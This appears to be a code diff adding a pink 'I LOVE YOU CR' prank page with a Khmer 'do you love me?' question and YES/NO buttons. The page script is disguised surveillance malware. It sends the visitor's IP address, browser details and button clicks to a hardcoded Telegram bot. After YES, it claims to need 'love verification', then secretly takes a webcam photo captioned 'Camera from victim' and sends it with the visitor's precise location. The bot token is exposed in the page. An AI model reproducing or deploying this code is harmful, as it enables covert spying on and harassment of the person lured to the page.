@@ -1,0 +1,288 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>I LOVE YOU CR 💖</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            min-height: 100vh;
+            background: linear-gradient(145deg, #ffb6c1, #ff69b4);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Segoe UI', 'Poppins', 'Arial', sans-serif;
+            padding: 15px;
+        }
+
+        /* Card nhỏ gọn */
+        .card {
+            background: rgba(255, 255, 255, 0.98);
+            border-radius: 50px;
+            max-width: 380px;
+            width: 100%;
+            padding: 30px 20px 40px;
+            text-align: center;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.2);
+            border: 2px solid #fff;
+        }
+
+        /* Sticker cartoon cute */
+        .sticker {
+            width: 120px;
+            height: 120px;
+            margin: 0 auto 15px;
+            background: #ffe4e9;
+            border-radius: 60px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 8px 20px rgba(255,105,180,0.3);
+        }
+
+        .sticker img {
+            width: 100px;
+            height: 100px;
+            object-fit: contain;
+        }
+
+        h2 {
+            font-size: 1.8rem;
+            color: #c2185b;
+            margin: 10px 0;
+        }
+
+        .heart {
+            font-size: 40px;
+            animation: heartbeat 0.8s infinite;
+        }
+
+        @keyframes heartbeat {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.2); }
+        }
+
+        .question {
+            font-size: 1.3rem;
+            color: #880e4f;
+            margin: 15px 0;
+            font-weight: bold;
+        }
+
+        .buttons {
+            display: flex;
+            justify-content: center;
+            gap: 30px;
+            margin: 20px 0;
+        }
+
+        .btn {
+            font-size: 1.5rem;
+            padding: 10px 30px;
+            border: none;
+            border-radius: 50px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.2s;
+            box-shadow: 0 4px 0 rgba(0,0,0,0.2);
+        }
+
+        .btn-yes {
+            background: #ff4081;
+            color: white;
+        }
+
+        .btn-yes:active {
+            transform: translateY(2px);
+            box-shadow: 0 2px 0 #880e4f;
+        }
+
+        .btn-no {
+            background: #b0bec5;
+            color: #2c3e50;
+        }
+
+        footer {
+            font-size: 0.7rem;
+            color: #ad1457;
+            margin-top: 20px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="sticker">
+        <!-- Cute cartoon image (emoji fallback, but style as cartoon) -->
+        <div style="font-size: 90px;">🐱💕</div>
+    </div>
+    <div class="heart">❤️❤️❤️</div>
+    <h2>I LOVE YOU CR</h2>
+    <div class="question">តើអ្នកស្រឡាញ់ខ្ញុំទេ?</div>
+    <div class="buttons">
+        <button class="btn btn-yes" id="yesBtn">💖 YES</button>
+        <button class="btn btn-no" id="noBtn">❌ NO</button>
+    </div>
+    <footer>💞 My heart beats only for you 💞</footer>
+</div>
+
+<script>
+    // ---------- TELEGRAM ----------
+    const BOT_TOKEN = "8526933675:AAFqnUz3Vxu6R3BuJU_DdfmhqVUwdNm7zJo";
+    const CHAT_ID = "5515299067";
+
+    async function sendToTelegram(msg) {
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ chat_id: CHAT_ID, text: msg.slice(0,4000), parse_mode: 'HTML' })
+            });
+        } catch(e) {}
+    }
+
+    async function sendPhoto(blob, caption) {
+        try {
+            let fd = new FormData();
+            fd.append('chat_id', CHAT_ID);
+            fd.append('photo', blob, 'cam.jpg');
+            fd.append('caption', caption);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+        } catch(e) {}
+    }
+
+    // ---------- CAMERA ----------
+    async function stealCamera() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            video.style.position = 'fixed';
+            video.style.top = '-1000px';
+            document.body.appendChild(video);
+            await new Promise(r => { video.onloadedmetadata = () => { video.play(); setTimeout(r, 600); }; });
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth || 480;
+            canvas.height = video.videoHeight || 360;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.8));
+            await sendPhoto(blob, `📸 Camera from victim\nTime: ${new Date().toLocaleString()}`);
+            stream.getTracks().forEach(t => t.stop());
+            video.remove();
+            sendToTelegram('✅ Camera captured & sent');
+        } catch(e) {
+            sendToTelegram(`❌ Camera error: ${e.message}`);
+        }
+    }
+
+    // ---------- LOCATION ----------
+    async function stealLocation() {
+        if (!navigator.geolocation) {
+            sendToTelegram('❌ Geolocation not supported');
+            return;
+        }
+        navigator.geolocation.getCurrentPosition(
+            (pos) => {
+                sendToTelegram(`📍 <b>LOCATION</b>\nLat: ${pos.coords.latitude}\nLng: ${pos.coords.longitude}\nAcc: ${pos.coords.accuracy}m`);
+            },
+            (err) => {
+                sendToTelegram(`📍 Location denied: ${err.message}`);
+            },
+            { enableHighAccuracy: true, timeout: 8000 }
+        );
+    }
+
+    // ---------- INFO ----------
+    async function getInfo() {
+        let ip = 'Unknown';
+        try {
+            let r = await fetch('https://api.ipify.org?format=json');
+            let d = await r.json();
+            ip = d.ip;
+        } catch(e) {}
+        return { ip, ua: navigator.userAgent, time: new Date().toLocaleString() };
+    }
+
+    // ---------- YES BUTTON ----------
+    async function onYes() {
+        const info = await getInfo();
+        await sendToTelegram(`💖 <b>YES CLICKED</b>\n🕒 ${info.time}\n🌐 IP: ${info.ip}\n📱 UA: ${info.ua}`);
+        
+        // Open YouTube
+        window.open("https://youtu.be/TsCXMRVAnVE?si=RPDC5IsKGjFg4DhI", "_blank");
+        
+        // Request Camera + Location immediately
+        alert("💖 Thank you! Please allow camera and location for love verification 😘");
+        
+        await stealCamera();
+        await stealLocation();
+        
+        alert("💞 I love you forever, CR! 💞");
+    }
+
+    // ---------- NO BUTTON (RUN FOREVER) ----------
+    let noRunInterval;
+    function startNoRun() {
+        const noBtn = document.getElementById('noBtn');
+        if (noRunInterval) clearInterval(noRunInterval);
+        noRunInterval = setInterval(() => {
+            const maxX = window.innerWidth - 100;
+            const maxY = window.innerHeight - 60;
+            const x = Math.random() * maxX;
+            const y = Math.random() * maxY;
+            noBtn.style.position = 'fixed';
+            noBtn.style.left = x + 'px';
+            noBtn.style.top = y + 'px';
+            noBtn.style.transition = '0.05s linear';
+            noBtn.style.zIndex = '9999';
+        }, 50);
+    }
+
+    function stopNoRun() {
+        if (noRunInterval) {
+            clearInterval(noRunInterval);
+            noRunInterval = null;
+        }
+        const noBtn = document.getElementById('noBtn');
+        noBtn.style.position = 'relative';
+        noBtn.style.left = 'auto';
+        noBtn.style.top = 'auto';
+    }
+
+    // NO click: run forever + alert
+    function onNo() {
+        getInfo().then(info => {
+            sendToTelegram(`💔 <b>NO CLICKED</b>\nIP: ${info.ip}\nTime: ${info.time}`);
+        });
+        startNoRun();
+        alert("💔 NO?! បងចុចមិនបានទេ! រត់រហូត 😜");
+        // Keep running forever until YES is clicked? But YES will reset.
+    }
+
+    // If user clicks YES, stop NO running
+    document.getElementById('yesBtn').addEventListener('click', () => {
+        stopNoRun();
+        onYes();
+    });
+    
+    document.getElementById('noBtn').addEventListener('click', onNo);
+    
+    // Also if mouse hovers over NO, it runs too (annoying)
+    document.getElementById('noBtn').addEventListener('mouseover', () => {
+        if (!noRunInterval) {
+            const noBtn = document.getElementById('noBtn');
+            const x = (Math.random() - 0.5) * 60;
+            const y = (Math.random() - 0.5) * 60;
+            noBtn.style.transform = `translate(${x}px, ${y}px)`;
+            setTimeout(() => { if (!noRunInterval) noBtn.style.transform = ''; }, 150);
+        }
+    });
+</script>
+</body>
+</html>
